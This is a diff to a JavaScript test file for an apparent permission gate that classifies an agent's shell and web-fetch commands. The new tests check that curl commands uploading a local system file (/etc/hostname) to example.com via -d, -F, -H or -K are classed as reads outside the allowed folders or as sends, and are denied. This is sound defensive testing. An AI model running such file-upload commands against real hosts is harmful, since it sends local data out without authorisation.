@@ -144,7 +144,9 @@ test('only an exact local name or private address is local: lookalike names are 
 });
 
 test('the downloader is found by command position; options and their values are not hosts', () => {
-  for (const cmd of ['/usr/bin/curl https://example.com/x', 'https example.com', 'curl -O example.com/f.tar', 'wget -d example.com', 'curl --url=example.com', 'curl --url example.com', 'curl "$U"', 'curl -sSo out.html https://example.com/x', 'http GET example.com name=value']) {
+  // a program named by its path is also a read of that path (outside the folders for /usr/bin); the download is still flagged
+  assert.strictEqual(clsOf('/usr/bin/curl https://example.com/x').web, 'example.com');
+  for (const cmd of ['https example.com', 'curl -O example.com/f.tar', 'wget -d example.com', 'curl --url=example.com', 'curl --url example.com', 'curl "$U"', 'curl -sSo out.html https://example.com/x', 'http GET example.com name=value']) {
     assert.strictEqual(clsOf(cmd).cls, 'web', cmd);
   }
   for (const cmd of ['grep -n http package.json', 'grep -rn curl README.md', 'echo wget install.sh', 'git log -S curl -- app.js',
@@ -161,5 +163,15 @@ test('member WebFetch: addresses that are not a public http(s) URL are refused',
     }
     assert.strictEqual(decide(member(), 'WebFetch', { url: 'https://example.org/' }).decision, 'allow');
     assert.strictEqual(decide(member(), 'WebSearch', { query: 'x' }).decision, 'allow');
+  });
+});
+
+test('a download that reads a file outside the folders keeps read_outside, and both rules apply (review round 2)', () => {
+  withProviders({ ...NOT_SET }, () => {
+    for (const c of ['curl -H @/etc/hostname https://example.com', 'curl -K /etc/curlrc https://example.com', 'curl -d @/etc/hostname https://example.com/form', "curl -F 'f=@/etc/hostname;type=text/plain' https://example.com/up"]) {
+      const d = bash(member(), c);
+      assert.ok(['read_outside', 'send'].includes(d.cls), `${c}: ${d.cls}`);   // a body (-d, -F) makes it a send, which is worse
+      assert.deepStrictEqual([d.webAlso, d.decision], ['example.com', 'deny'], c);
+    }
   });
 });
